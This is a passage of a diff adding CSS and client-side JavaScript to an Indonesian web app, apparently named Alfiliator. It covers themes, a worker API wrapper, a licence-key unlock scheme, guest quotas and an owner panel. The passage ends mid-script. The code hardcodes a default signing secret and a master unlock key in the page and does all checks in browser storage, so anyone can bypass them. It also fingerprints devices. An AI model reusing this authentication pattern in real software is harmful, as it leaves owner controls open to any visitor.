+.room .rd{font-size:9.5px;color:var(--muted);flex:1;line-height:1.55}
+.room .rm{font-size:9px;color:var(--dim)}
+.disc{display:flex;flex-direction:column;gap:8px;margin-top:8px}
+.dmsg{border:1px solid var(--line);border-radius:var(--r);padding:9px;background:color-mix(in srgb,var(--panel) 85%,transparent)}
+.dmsg .who{font-size:10px;color:var(--neon2);font-weight:700}
+.dmsg .when{font-size:8.5px;color:var(--dim);margin-left:6px}
+.dmsg .txt{font-size:11px;color:var(--txt);margin-top:4px;white-space:pre-wrap;word-break:break-word}
+.dmsg .act{display:flex;gap:9px;margin-top:6px;font-size:9px;color:var(--dim)}
+.dmsg .act span{cursor:pointer}
+.dmsg .act span:hover{color:var(--neon2)}
+
+.sw{grid-template-columns:repeat(8,1fr)}
+#gear:active{transform:scale(.92)}
+
+.scanwrap{position:relative;height:230px;border:1px solid var(--line);border-radius:var(--r);
+  background:radial-gradient(80% 70% at 50% 90%,color-mix(in srgb,var(--neon) 10%,transparent),transparent 70%);overflow:hidden}
+.scanwrap canvas{width:100%;height:100%;display:block}
+.scanhud{position:absolute;left:0;right:0;bottom:0;display:flex;justify-content:space-between;
+  padding:5px 8px;font-size:9px;color:var(--dim);background:linear-gradient(transparent,rgba(0,0,0,.65))}
+.scanhud span:first-child{color:var(--neon2);letter-spacing:.12em;text-transform:uppercase}
+
+.acard .meta{font-size:8.5px;color:var(--dim);letter-spacing:.04em}
+
+#bgfx2{position:fixed;inset:-25%;z-index:0;pointer-events:none;opacity:.28}
+@keyframes fxA{to{transform:translate(-46px,-46px)}}
+@keyframes fxB{from{transform:translateY(0)}to{transform:translateY(-64px)}}
+@keyframes fxC{from{transform:translateX(0)}to{transform:translateX(-72px)}}
+@keyframes fxD{to{transform:rotate(360deg)}}
+@keyframes fxE{0%,100%{opacity:.15}50%{opacity:.45}}
+body[data-fx="1"] #bgfx2{background-image:linear-gradient(color-mix(in srgb,var(--neon) 40%,transparent) 1px,transparent 1px),linear-gradient(90deg,color-mix(in srgb,var(--neon) 40%,transparent) 1px,transparent 1px);background-size:46px 46px;animation:fxA 16s linear infinite}
+body[data-fx="2"] #bgfx2{background-image:radial-gradient(circle,color-mix(in srgb,var(--neon) 55%,transparent) 1.6px,transparent 1.7px);background-size:22px 22px;animation:fxA 30s linear infinite}
+body[data-fx="3"] #bgfx2{background-image:repeating-linear-gradient(90deg,color-mix(in srgb,var(--neon) 45%,transparent) 0 1px,transparent 1px 3px);background-size:120px 100%;animation:fxC 2.6s linear infinite}
+body[data-fx="4"] #bgfx2{background-image:repeating-linear-gradient(0deg,color-mix(in srgb,var(--neon) 30%,transparent) 0 1px,transparent 1px 4px);animation:fxB 9s linear infinite}
+body[data-fx="5"] #bgfx2{background-image:repeating-linear-gradient(45deg,color-mix(in srgb,var(--neon) 35%,transparent) 0 1px,transparent 1px 26px),repeating-linear-gradient(-45deg,color-mix(in srgb,var(--neon) 22%,transparent) 0 1px,transparent 1px 26px);animation:fxA 34s linear infinite}
+body[data-fx="6"] #bgfx2{background:conic-gradient(from 0deg,transparent 0 300deg,color-mix(in srgb,var(--neon) 26%,transparent) 340deg,transparent 360deg);animation:fxD 14s linear infinite;opacity:.22}
+body[data-fx="7"] #bgfx2{background-image:repeating-radial-gradient(circle at 50% 60%,color-mix(in srgb,var(--neon) 30%,transparent) 0 1px,transparent 1px 44px);animation:fxE 7s ease-in-out infinite}
+body[data-fx="8"] #bgfx2{background-image:repeating-linear-gradient(0deg,color-mix(in srgb,var(--neon) 40%,transparent) 0 2px,transparent 2px 8px),repeating-linear-gradient(90deg,color-mix(in srgb,var(--neon) 18%,transparent) 0 1px,transparent 1px 90px);animation:fxB 5s linear infinite}
+body[data-fx="9"] #bgfx2{background-image:radial-gradient(color-mix(in srgb,var(--neon) 60%,transparent) 1px,transparent 1.4px);background-size:14px 14px;animation:fxA 12s linear infinite, fxE 3s ease-in-out infinite}
+body[data-fx="10"] #bgfx2{background-image:linear-gradient(135deg,color-mix(in srgb,var(--neon) 30%,transparent) 25%,transparent 25%,transparent 50%,color-mix(in srgb,var(--neon) 30%,transparent) 50%,color-mix(in srgb,var(--neon) 30%,transparent) 75%,transparent 75%);background-size:34px 34px;animation:fxA 20s linear infinite}
+#tour{position:fixed;left:12px;right:12px;bottom:56px;z-index:210;max-width:420px;margin:0 auto;
+  background:var(--panel);border:1px solid var(--line2);border-radius:var(--r);padding:12px;
+  box-shadow:0 8px 30px rgba(0,0,0,.6);display:none}
+#tour.on{display:block}
+#tour .tt{font-size:10px;color:var(--dim);letter-spacing:.1em;margin-bottom:4px}
+#tour .tb{font-size:11.5px;color:var(--txt);line-height:1.6}
+#tour .tact{display:flex;gap:7px;margin-top:10px}
+#tour .tact .btn{font-size:10px;padding:6px 10px}
+#tour .tact .btn:last-child{margin-left:auto}
+.colwrap{display:flex;gap:6px;align-items:center}
+.colwrap input[type=color]{width:100%;height:26px}
+
+#bgfx2{opacity:.42}
+body[data-fx="1"] .hero::before{background-image:linear-gradient(color-mix(in srgb,var(--neon) 26%,transparent) 1px,transparent 1px),linear-gradient(90deg,color-mix(in srgb,var(--neon) 26%,transparent) 1px,transparent 1px);background-size:38px 38px;animation:drift 15s linear infinite}
+body[data-fx="2"] .hero::before{background-image:radial-gradient(circle,color-mix(in srgb,var(--neon) 60%,transparent) 2px,transparent 2.2px);background-size:26px 26px;animation:fxA 26s linear infinite}
+body[data-fx="3"] .hero::before{background-image:repeating-linear-gradient(90deg,color-mix(in srgb,var(--neon) 45%,transparent) 0 1px,transparent 1px 4px);background-size:140px 100%;animation:fxC 2.2s linear infinite}
+body[data-fx="4"] .hero::before{background-image:repeating-linear-gradient(0deg,color-mix(in srgb,var(--neon) 34%,transparent) 0 1px,transparent 1px 5px);animation:fxB 7s linear infinite}
+body[data-fx="5"] .hero::before{background-image:repeating-linear-gradient(45deg,color-mix(in srgb,var(--neon) 40%,transparent) 0 1px,transparent 1px 22px),repeating-linear-gradient(-45deg,color-mix(in srgb,var(--neon) 24%,transparent) 0 1px,transparent 1px 22px);animation:fxA 28s linear infinite}
+body[data-fx="6"] .hero::before{background:conic-gradient(from 0deg,transparent 0 290deg,color-mix(in srgb,var(--neon) 34%,transparent) 330deg,transparent 360deg);animation:fxD 11s linear infinite}
+body[data-fx="7"] .hero::before{background-image:repeating-radial-gradient(circle at 50% 60%,color-mix(in srgb,var(--neon) 38%,transparent) 0 1px,transparent 1px 40px);animation:fxE 5s ease-in-out infinite}
+body[data-fx="8"] .hero::before{background-image:repeating-linear-gradient(0deg,color-mix(in srgb,var(--neon) 46%,transparent) 0 2px,transparent 2px 9px),repeating-linear-gradient(90deg,color-mix(in srgb,var(--neon) 20%,transparent) 0 1px,transparent 1px 100px);animation:fxB 4s linear infinite}
+body[data-fx="9"] .hero::before{background-image:radial-gradient(color-mix(in srgb,var(--neon) 70%,transparent) 1.4px,transparent 1.8px);background-size:16px 16px;animation:fxA 10s linear infinite,fxE 3s ease-in-out infinite}
+body[data-fx="10"] .hero::before{background-image:linear-gradient(135deg,color-mix(in srgb,var(--neon) 34%,transparent) 25%,transparent 25%,transparent 50%,color-mix(in srgb,var(--neon) 34%,transparent) 50%,color-mix(in srgb,var(--neon) 34%,transparent) 75%,transparent 75%);background-size:30px 30px;animation:fxA 18s linear infinite}
+
+.scanwrap{border-color:var(--line2);box-shadow:0 0 0 1px color-mix(in srgb,var(--neon) 12%,transparent) inset,0 12px 40px -18px color-mix(in srgb,var(--neon) 40%,transparent)}
+.scanwrap:before{content:"";position:absolute;inset:0;z-index:0;pointer-events:none;
+  background:repeating-linear-gradient(0deg,transparent 0 2px,color-mix(in srgb,var(--neon) 5%,transparent) 2px 3px)}
+.panel{border-color:color-mix(in srgb,var(--neon) 22%,var(--line))}
+.btn{letter-spacing:.03em}
+.btn.solid{box-shadow:0 6px 18px -10px color-mix(in srgb,var(--neon) 70%,transparent)}
+.hud{letter-spacing:.2em}
+.out{line-height:1.65}
+
+#bgfx2{opacity:.6}
+.shfloat{position:fixed;right:11px;bottom:14px;z-index:150;width:36px;height:36px;border-radius:50%;
+  background:var(--panel2);border:1px solid var(--line2);color:var(--neon2);display:grid;place-items:center;
+  font-size:15px;font-weight:700;cursor:pointer}
+.shfloat:hover{background:color-mix(in srgb,var(--neon) 16%,transparent)}
+.fxprev{height:44px;border:1px solid var(--line);border-radius:var(--r);margin-top:6px;position:relative;overflow:hidden;
+  background:var(--bg)}
+.fxprev i{position:absolute;inset:-30%;display:block}
+.fxprev[data-p="1"] i{background-image:linear-gradient(color-mix(in srgb,var(--neon) 45%,transparent) 1px,transparent 1px),linear-gradient(90deg,color-mix(in srgb,var(--neon) 45%,transparent) 1px,transparent 1px);background-size:20px 20px;animation:fxA 6s linear infinite}
+.fxprev[data-p="2"] i{background-image:radial-gradient(circle,color-mix(in srgb,var(--neon) 80%,transparent) 2px,transparent 2.4px);background-size:16px 16px;animation:fxA 12s linear infinite}
+.fxprev[data-p="3"] i{background-image:repeating-linear-gradient(90deg,color-mix(in srgb,var(--neon) 60%,transparent) 0 1px,transparent 1px 4px);background-size:70px 100%;animation:fxC 1.6s linear infinite}
+.fxprev[data-p="4"] i{background-image:repeating-linear-gradient(0deg,color-mix(in srgb,var(--neon) 45%,transparent) 0 1px,transparent 1px 4px);animation:fxB 3s linear infinite}
+.fxprev[data-p="5"] i{background-image:repeating-linear-gradient(45deg,color-mix(in srgb,var(--neon) 55%,transparent) 0 1px,transparent 1px 12px),repeating-linear-gradient(-45deg,color-mix(in srgb,var(--neon) 30%,transparent) 0 1px,transparent 1px 12px);animation:fxA 9s linear infinite}
+.fxprev[data-p="6"] i{background:conic-gradient(from 0deg,transparent 0 280deg,color-mix(in srgb,var(--neon) 50%,transparent) 330deg,transparent 360deg);animation:fxD 4s linear infinite}
+.fxprev[data-p="7"] i{background-image:repeating-radial-gradient(circle at 50% 50%,color-mix(in srgb,var(--neon) 55%,transparent) 0 1px,transparent 1px 14px);animation:fxE 2s ease-in-out infinite}
+.fxprev[data-p="8"] i{background-image:repeating-linear-gradient(0deg,color-mix(in srgb,var(--neon) 65%,transparent) 0 2px,transparent 2px 7px);animation:fxB 2s linear infinite}
+.fxprev[data-p="9"] i{background-image:radial-gradient(color-mix(in srgb,var(--neon) 90%,transparent) 1.4px,transparent 1.8px);background-size:10px 10px;animation:fxA 5s linear infinite,fxE 1.6s ease-in-out infinite}
+.fxprev[data-p="10"] i{background-image:linear-gradient(135deg,color-mix(in srgb,var(--neon) 50%,transparent) 25%,transparent 25%,transparent 50%,color-mix(in srgb,var(--neon) 50%,transparent) 50%,color-mix(in srgb,var(--neon) 50%,transparent) 75%,transparent 75%);background-size:18px 18px;animation:fxA 7s linear infinite}
+body[data-fx="2"] #bgfx2,body[data-fx="2"] .hero::before{opacity:.55}
+body[data-fx="3"] #bgfx2{opacity:.5}
+
+@media print{
+  .nav,.foot,.briefbar,#gear,#sdrawer,#mask,.shfloat,.wafloat,#bgfx2,.hero::before,.no-print{display:none!important}
+  body{background:#fff;color:#111;font-size:11pt}
+  .panel,.out{border-color:#bbb;background:#fff;color:#111}
+  .pageh{color:#000}
+  a{color:#111;text-decoration:none}
+}
+.sig{border:1px dashed var(--line2);border-radius:var(--r);background:#fff;touch-action:none;display:block;width:100%}
+.sigwrap{position:relative}
+.uline{border-bottom:1px solid var(--line);padding:5px 0;font-size:10.5px;display:flex;justify-content:space-between;gap:10px}
+.uline b{color:var(--neon2)}
+.up{color:var(--neon)}.down{color:var(--red)}
+.tpl{border:1px solid var(--line);border-radius:var(--r);overflow:hidden;background:color-mix(in srgb,var(--panel) 85%,transparent)}
+.tpl .thumb{height:96px;background:linear-gradient(135deg,color-mix(in srgb,var(--neon) 20%,transparent),transparent 70%);display:grid;place-items:center;font-size:22px;color:var(--neon2)}
+.tpl .body{padding:9px}
+
+#bgfx3{position:fixed;inset:0;width:100%;height:100%;z-index:2;pointer-events:none;opacity:.5;
+  -webkit-mask-image:radial-gradient(120% 100% at 50% 40%,#000 25%,rgba(0,0,0,.6) 65%,transparent 100%);
+  mask-image:radial-gradient(120% 100% at 50% 40%,#000 25%,rgba(0,0,0,.6) 65%,transparent 100%)}
+#bgfx2{display:none}
+.hero::before{opacity:.28}
+.nav,.hero,.wrap,.foot,.side,.dashmain{position:relative;z-index:3}
+#gear,#sdrawer,.wafloat,.shfloat,#tour,.briefbar,.toast{position:fixed;z-index:160}
+#sdrawer{z-index:170}#mask{z-index:165}#tour{z-index:210}.toast{z-index:200}
+
+.ownbadge{display:inline-block;margin-left:8px;padding:2px 7px;border:1px solid #7dffb0;border-radius:4px;font-size:9px;letter-spacing:.14em;color:#7dffb0}
+body.guest .ownonly{opacity:.55}
+
+body.isguest::after{content:'TAMU · ALFILIATOR';position:fixed;top:44%;left:50%;
+ transform:translate(-50%,-50%) rotate(-28deg);font-size:clamp(34px,9vw,90px);font-weight:800;
+ letter-spacing:.14em;color:rgba(125,255,176,.055);pointer-events:none;z-index:1;white-space:nowrap}
+#qchip{position:fixed;left:12px;bottom:12px;z-index:80;padding:7px 12px;border-radius:99px;
+ background:rgba(6,12,9,.9);border:1px solid var(--line);font-size:11px;opacity:.85}
+body:not(.isguest) #ownpanel{display:block}
+body.isguest #ownpanel{display:none}
+
+.blurred{filter:blur(6px);user-select:none}
+
+</style>
+</head><body>
+<!--WZ_ENGINE-->
+<script>
+(function(){
+var W=window;
+function api(){ try{ return (localStorage.getItem('wz.api')||'').replace(/\/+$/,'') }catch(e){ return '' } }
+function on(){ return !!api() }
+async function pos(jalur,data){
+  var b=api(); if(!b) throw new Error('worker belum diatur');
+  var r=await fetch(b+jalur,{method:'POST',headers:{'content-type':'application/json'},body:JSON.stringify(data||{})});
+  return r.json();
+}
+function buka(kunci,dev){ return pos('/buka',{kunci:kunci,dev:dev}) }
+function cek(token,dev){ return pos('/cek',{token:token,dev:dev}) }
+function cabut(token,id){ return pos('/cabut',{token:token,id:id}) }
+function affBuat(token){ return pos('/aff',{aksi:'buat',token:token}) }
+function affCek(kode){ return pos('/aff',{aksi:'cek',kode:kode}) }
+function status(){ return pos('/status',{}) }
+function dns(nama,tipe){ return pos('/dns',{nama:nama,tipe:tipe}) }
+function terjemah(teks,dari,ke){ return pos('/terjemah',{teks:teks,dari:dari,ke:ke}) }
+function token(){ try{ var s=JSON.parse(localStorage.getItem('wz.sess')||'null'); return s&&s.tok?s.tok:'' }catch(e){ return '' } }
+function dev(){ try{ return (localStorage.getItem('wz.dev')||'') }catch(e){ return '' } }
+
+function terjemahPasang(){
+  var box=document.querySelector('[id*="trj"],[id*="trans"],[id*="terjemah"]');
+  if(!box||box.dataset.wr||!on()) return;
+  box.dataset.wr='1';
+  var btn=document.createElement('button');
+  btn.className='btn'; btn.textContent='Terjemahan mesin (worker)';
+  var out=document.createElement('div'); out.className='out';
+  btn.onclick=async function(){
+    var teks=box.value||box.textContent||'';
+    if(!teks.trim()){ out.textContent='Isi teks dulu'; return }
+    out.textContent='menerjemahkan…';
+    try{
+      var r=await terjemah(teks,'id','en');
+      out.textContent=r.ok?r.hasil:('gagal: '+r.why);
+    }catch(e){ out.textContent='worker tak terjangkau' }
+  };
+  box.parentElement.appendChild(btn); box.parentElement.appendChild(out);
+}
+document.addEventListener('DOMContentLoaded',terjemahPasang);
+
+W.WZR={on:on,api:api,buka:buka,cek:cek,cabut:cabut,affBuat:affBuat,affCek:affCek,
+  status:status,dns:dns,terjemah:terjemah,token:token,dev:dev};
+})();
+
+</script>
+<script>
+(function(){
+'use strict';
+var DEF='d7a341534e4ef9177ca8de9e4bdfaff4', DEFM='WZ-MAST.5E11CC3E-1D3A813533D280';
+var TTL=45*60*1000, MAX=5, COOL=10*60*1000, MAXDEV=2;
+function LS(){ return window.__realLS||localStorage }
+function g(k,d){try{return LS().getItem(k)||d}catch(e){return d}}
+function st(k,v){try{LS().setItem(k,v)}catch(e){}}
+function rm(k){try{LS().removeItem(k)}catch(e){}}
+function sec(){ return g('wz.secret',DEF) }
+function master(){ return g('wz.master',DEFM) }
+function enc(s){return new TextEncoder().encode(s)}
+function hex(b){var u=new Uint8Array(b),o='';for(var i=0;i<u.length;i++)o+=('0'+u[i].toString(16)).slice(-2);return o}
+function rnd(n){var a=new Uint8Array(n);crypto.getRandomValues(a);return hex(a).slice(0,n).toUpperCase()}
+function dj(s){var h=5381;for(var i=0;i<s.length;i++)h=((h<<5)+h+s.charCodeAt(i))>>>0;return ('00000000'+h.toString(16)).slice(-8).toUpperCase()}
+function same(a,b){ if(a.length!==b.length) return false; var r=0; for(var i=0;i<a.length;i++) r|=a.charCodeAt(i)^b.charCodeAt(i); return r===0 }
+function norm(v){ return String(v||'').toUpperCase().replace(/[^A-Z0-9.\-]/g,'') }
+function subtle(){ return !!(window.crypto && crypto.subtle) }
+async function hmac(p){
+  var k=await crypto.subtle.importKey('raw',enc(sec()),{name:'HMAC',hash:'SHA-256'},false,['sign']);
+  return hex(await crypto.subtle.sign('HMAC',k,enc(p))).slice(0,14).toUpperCase();
+}
+function chk(p,sg){ return dj(p+sg).slice(0,2) }
+async function make(days,scope){
+  var id=rnd(4), exp=Date.now()+Math.round(days)*864e5;
+  var p='WZ-'+id+'.'+Math.floor(exp/1000).toString(36).toUpperCase()+'.'+(scope||'P');
+  var useH=subtle(), sg;
+  try{ sg=useH?await hmac(p):dj(sec()+p) }catch(e){ useH=false; sg=dj(sec()+p) }
+  return p+'-'+(useH?'H':'D')+sg+chk(p,sg);
+}
+async function verify(raw){
+  var k=norm(raw);
+  if(!k) return {ok:false,why:'Kunci kosong'};
+  if(same(k,norm(master()))) return {ok:true,id:'MAST',exp:0,scope:'P',master:true};
+  var m=k.match(/^WZ-([A-Z0-9]{4})\.([A-Z0-9]+)\.([PT])-([HD])([A-F0-9]{14})([A-F0-9]{2})$/);
+  if(!m) return {ok:false,why:'Format tidak dikenali'};
+  var p='WZ-'+m[1]+'.'+m[2]+'.'+m[3], want=m[5];
+  if(chk(p,want)!==m[6]) return {ok:false,why:'Kode periksa salah (kunci terpotong?)'};
+  var got=null;
+  if(m[4]==='H'){ if(!subtle()) return {ok:false,why:'Tanpa WebCrypto, pakai kunci -D'}; try{ got=await hmac(p) }catch(e){} }
+  else got=dj(sec()+p);
+  if(!got||!same(got,want)) return {ok:false,why:'Tanda tangan tidak cocok'};
+  var exp=parseInt(m[2],36)*1000;
+  if(!(exp>Date.now())) return {ok:false,why:'Kunci kedaluwarsa'};
+  if(revoked(m[1])) return {ok:false,why:'Kunci dicabut'};
+  return {ok:true,id:m[1],exp:exp,scope:m[3]};
+}
+function revoked(id){ try{ return JSON.parse(g('wz.rev','[]')).indexOf(id)>=0 }catch(e){ return false } }
+function revoke(id){ try{ var a=JSON.parse(g('wz.rev','[]')); if(a.indexOf(id)<0){a.push(id); st('wz.rev',JSON.stringify(a))} }catch(e){} }
+function fp(){return [navigator.userAgent,navigator.language,screen.width+'x'+screen.height,
+  screen.colorDepth,new Date().getTimezoneOffset(),navigator.hardwareConcurrency||0].join('|')}
+function fpHash(){ return dj(fp()) }
+function devs(){ try{ return JSON.parse(g('wz.devs','{}')) }catch(e){ return {} } }
+async function tok(id,exp,scope){
+  var p=id+'|'+exp+'|'+scope+'|'+fpHash();
+  return p+'|'+dj(sec()+'T'+p);
+}
+function tokOk(t){
+  var a=String(t||'').split('|');
+  if(a.length!==5) return null;
+  var p=a.slice(0,4).join('|'), sg=a[4];
+  if(dj(sec()+'T'+p)!==sg) return null;
+  var exp=+a[1];
+  if(!(exp>Date.now())) return null;
+  if(a[3]!==fpHash()) return null;
+  if(revoked(a[0])) return null;
+  return {id:a[0],exp:exp,scope:a[2]};
+}
+function sess(){ return tokOk(g('wz.sess','')) }
+function state(){
+  var s=sess(); if(!s){ if(g('wz.sess','')) rm('wz.sess'); return 'guest' }
+  return 'owner';
+}
+async function check(){
+  var s=sess(); if(!s){ rm('wz.sess'); return false }
+  var v=await verify(s.id==='MAST'?master():g('wz.key',''));
+  if(!v.ok){ rm('wz.sess'); return false }
+  return true;
+}
+function att(){ try{return JSON.parse(g('wz.att','{"n":0,"t":0}'))}catch(e){return {n:0,t:0}} }
+function cooling(){ var a=att(); return (a.n>=MAX&&Date.now()-a.t<COOL)?Math.ceil((COOL-(Date.now()-a.t))/60000):0 }
+async function unlock(rawkey){
+  var c=cooling(); if(c) return {ok:false,why:'Tunggu '+c+' menit'};
+  var v=await verify(rawkey);
+  if(!v.ok){
+    var a=att(); if(a.n>=MAX||Date.now()-a.t>COOL) a={n:0,t:0};
+    a.n++; a.t=Date.now(); st('wz.att',JSON.stringify(a));
+    return {ok:false,why:v.why+' ('+a.n+'/'+MAX+')'};
+  }
+  var d=devs(), list=d[v.id]||[];
+  if(list.indexOf(fpHash())<0){
+    if(list.length>=MAXDEV && v.id!=='MAST') return {ok:false,why:'Kunci sudah dipakai di '+MAXDEV+' perangkat'};
+    list.push(fpHash()); d[v.id]=list; st('wz.devs',JSON.stringify(d));
+  }
+  var exp=Date.now()+TTL;
+  st('wz.sess',await tok(v.id,exp,v.scope));
+  st('wz.key',norm(rawkey));
+  st('wz.att','{"n":0,"t":0}');
+  log('Buka panel '+v.id);
+  dispatchEvent(new Event('wzchange'));
+  return {ok:true,id:v.id,scope:v.scope};
+}
+function lock(){ rm('wz.sess'); log('Kunci panel'); dispatchEvent(new Event('wzchange')) }
+function left(){ var s=sess(); return s?Math.max(0,s.exp-Date.now()):0 }
+function ghost(){ return g('wz.ghost','0')==='1' }
+function ghostSet(on){ st('wz.ghost',on?'1':'0') }
+function log(m){ try{ var a=JSON.parse(g('wz.audit','[]')); a.unshift({t:Date.now(),m:m}); st('wz.audit',JSON.stringify(a.slice(0,200))) }catch(e){} }
+function audit(){ try{return JSON.parse(g('wz.audit','[]'))}catch(e){return []} }
+function affOk(code){
+  var k=norm(code).replace(/^WZ-?AFF-?/,'');
+  var m=k.match(/^([A-Z0-9]{4})-([A-F0-9]{4})$/);
+  return !!m && dj('AFF'+m[1]).slice(0,4)===m[2];
+}
+function affMake(){ var c=rnd(4); return 'WZ-AFF-'+c+'-'+dj('AFF'+c).slice(0,4) }
+function sidik(){ return dj(sec()).slice(0,8) }
+function reset(){ ['wz.secret','wz.master','wz.sess','wz.key','wz.att','wz.rev','wz.devs'].forEach(rm); log('Reset kunci'); dispatchEvent(new Event('wzchange')) }
+async function rotate(){
+  st('wz.secret',rnd(16).toLowerCase());
+  st('wz.master','WZ-MAST.'+rnd(8)+'-'+rnd(14));
+  ['wz.sess','wz.key','wz.rev','wz.devs'].forEach(rm);
+  log('Rotasi kunci induk');
+  dispatchEvent(new Event('wzchange'));
+  return master();
+}
+function diag(){ var s=sess(); return {ada:true,subtle:subtle(),state:state(),sesi:!!s,
+  sisa:s?Math.ceil((s.exp-Date.now())/60000):0, masterBawaan:norm(master())===norm(DEFM),
+  devCocok:!!s, sidik:sidik(), cabut:(function(){try{return JSON.parse(g('wz.rev','[]')).length}catch(e){return 0}})()}; }
+window.WZK={make:make,verify:verify,state:state,check:check,unlock:unlock,lock:lock,left:left,
+  ghost:ghost,ghostSet:ghostSet,log:log,audit:audit,affOk:affOk,affMake:affMake,rotate:rotate,
+  reset:reset,master:master,sidik:sidik,diag:diag,revoke:revoke,revoked:revoked,TTL:TTL,cooling:cooling};
+})();
+</script>
+<script>
+(function(){
+var W=window;
+try{ if(!W.__realLS) W.__realLS=W.localStorage }catch(e){ W.__realLS=null }
+var LIM={scan:5,leak:3,pdf:2}, OWNER=false;
+var proxy={
+  getItem:function(k){return sessionStorage.getItem(k)},
+  setItem:function(k,v){sessionStorage.setItem(k,v)},
+  removeItem:function(k){sessionStorage.removeItem(k)},
+  clear:function(){sessionStorage.clear()},
+  key:function(i){return sessionStorage.key(i)},
+  get length(){return sessionStorage.length}
+};
+function swap(useReal){
+  try{ Object.defineProperty(W,'localStorage',{value:useReal?W.__realLS:proxy,configurable:true,writable:true}) }catch(e){}
+}
+function isOwner(){ return !!(W.WZK&&W.WZK.state&&W.WZK.state()==='owner') }
+function qget(){ try{return JSON.parse(sessionStorage.getItem('wz.q')||'{}')}catch(e){return {}} }
+function qset(o){ try{sessionStorage.setItem('wz.q',JSON.stringify(o))}catch(e){} }
+function use(kind){
+  if(isOwner()) return true;
+  var l=LIM[kind]; if(!l) return true;
+  var o=qget(), n=o[kind]||0;
+  if(n>=l) return false;
+  o[kind]=n+1; qset(o); paint(); return true;
+}
+function toast(msg){
+  var t=document.getElementById('wztoast');
+  if(!t){
+    t=document.createElement('div'); t.id='wztoast';
+    t.style.cssText='position:fixed;left:50%;bottom:22px;transform:translateX(-50%);z-index:120;max-width:86vw;padding:10px 16px;border-radius:10px;background:#101a14;border:1px solid #2b6b46;color:#d6ffe6;font-size:13px;display:none';
+    document.body.appendChild(t);
+  }
+  t.textContent=msg; t.style.display='block';
+  clearTimeout(t._h); t._h=setTimeout(function(){t.style.display='none'},4200);
+}
+function paint(){
+  var b=document.body; if(!b) return;
+  b.classList.toggle('isowner',isOwner());
+  b.classList.toggle('isguest',!isOwner());
+  var chip=document.getElementById('qchip');
+  if(isOwner()){
+    if(chip) chip.remove();
+    document.querySelectorAll('a.ownonly,a[href$="admin.html"],a[href$="kunci.html"]').forEach(function(a){a.style.opacity='';a.style.pointerEvents=''});
+  }else{
+    var o=qget();
+    var txt='Tamu · pindai '+(LIM.scan-(o.scan||0))+' · bocor '+(LIM.leak-(o.leak||0))+' · PDF '+(LIM.pdf-(o.pdf||0));
+    if(!chip){ chip=document.createElement('div'); chip.id='qchip'; document.body.appendChild(chip) }
+    chip.textContent=txt;
+  }
+}
+function hook(){
+  return;
+  document.querySelectorAll('[onclick]').forEach(function(el){
+    if(el.dataset.qh) return; el.dataset.qh='1';
+    var src=el.getAttribute('onclick')||'';
+    var kind=/pindai|scan|deteksi/i.test(src)?'scan':/export|pdf|cetak|print/i.test(src)?'pdf':/cek|check|bocor|leak|audit/i.test(src)?'leak':null;
+    if(!kind) return;
+    var orig=el.onclick;
+    el.onclick=function(e){
+      if(!use(kind)){
+        toast('Batas tamu habis ('+kind+' '+LIM[kind]+'/sesi). Buka dengan kunci pemilik untuk tanpa batas.');
+        return false;
+      }
+      return orig.call(el,e);
+    };
+  });
+}
+function classify(el){
+  var t=((el.id||'')+' '+(el.className||'')+' '+(el.getAttribute('onclick')||'')+' '+(el.textContent||'')).toLowerCase();
+  if(/simpan|save|terapkan|atur|setel|konfigurasi|impor|import|ekspor data|reset|hapus|rotasi|cabut|kunci api|api key|ghost|pintu admin|broadcast|siarkan/.test(t)) return 'kontrol';
+  if(/pindai|scan|deteksi|export|pdf|cetak|print|unduh|cek|check|bocor|leak|audit|periksa|uji|hitung|estimasi/.test(t)) return 'alat';
+  if(/pesan|order|beli|paket|konsultasi|hubungi|whatsapp|wa\.me|mailto|tema|theme|warna|bahasa/.test(t)) return 'pesan';
+  return null;
+}
+function quotaCapture(){
+  document.addEventListener('click',function(e){
+    if(isOwner()) return;
+    var el=e.target.closest&&e.target.closest('button,.btn,a.btn');
+    if(!el) return;
+    var k=classify(el);
+    if(!k||k==='pesan') return;
+    if(k==='kontrol'){
+      e.preventDefault(); e.stopPropagation();
+      toast('Kontrol khusus pemilik. Alat tetap bisa dipakai tamu.');
+      return;
+    }
+    if(!use(k)){
+      e.preventDefault(); e.stopPropagation();
+      toast('Kuota tamu habis ('+k+' '+LIM[k]+'/sesi). Buka kunci untuk tanpa batas.');
+    }
+  },true);
+}
+function tandai(){
+  document.querySelectorAll('button,.btn').forEach(function(el){
+    if(el.dataset.td) return;
+    el.dataset.td='1';
+    if(classify(el)==='kontrol'){ el.classList.add('terkunci'); if(!el.title) el.title='Kontrol khusus pemilik' }
+  });
+}
+function trail(){
+  var p=(location.pathname.split('/').pop()||'index.html');
+  try{
+    var a=JSON.parse(localStorage.getItem('wz.trail')||'[]');
+    if(a.length&&a[0].p===p&&Date.now()-a[0].t<60000) return;
+    a.unshift({t:Date.now(),p:p});
+    localStorage.setItem('wz.trail',JSON.stringify(a.slice(0,200)));
+  }catch(e){}
+}
+function panel(){
+  if(!/admin\.html$/.test(location.pathname)) return;
+  var wrap=document.querySelector('.wrap')||document.body;
+  var d=document.createElement('div');
+  d.className='panel ownonly'; d.id='ownpanel';
+  d.innerHTML='<div class="ph">Panel Pemilik</div>'
+   +'<div class="note">Hanya tampil untuk pemilik. Tamu tidak melihat ini.</div>'
+   +'<div class="row"><button class="btn ghost" id="pTrail">Muat jejak tamu</button>'
+   +'<button class="btn ghost" id="pExp">Ekspor data</button>'
+   +'<button class="btn ghost" id="pRot">Rotasi kunci induk</button>'
+   +'<button class="btn ghost" id="pPurge">Hapus data tamu</button></div>'
+   +'<div class="row"><input id="pApi" placeholder="https://worker.workers.dev" style="flex:1">'
+   +'<button class="btn ghost" id="pApiSave">Simpan URL worker</button>'
+   +'<button class="btn ghost" id="pApiTest">Uji</button></div>'
+   +'<div class="out" id="pOut">—</div>';
+  wrap.appendChild(d);
+  d.querySelector('#pTrail').onclick=function(){
+    var a=JSON.parse((W.__realLS||localStorage).getItem('wz.trail')||'[]');
+    d.querySelector('#pOut').innerHTML = a.length ? a.slice(0,40).map(function(x){
+      return new Date(x.t).toLocaleString('id-ID')+' — '+x.p;
+    }).join('<br>') : 'belum ada jejak';
+  };
+  d.querySelector('#pExp').onclick=function(){
+    var L=W.__realLS||localStorage, o={};
+    for(var i=0;i<L.length;i++){ var k=L.key(i); if(k.indexOf('wz.')===0) o[k]=L.getItem(k) }
+    var b=new Blob([JSON.stringify(o,null,2)],{type:'application/json'});
+    var a=document.createElement('a'); a.href=URL.createObjectURL(b);
+    a.download='alfiliator-data-'+Date.now()+'.json'; a.click();
+  };
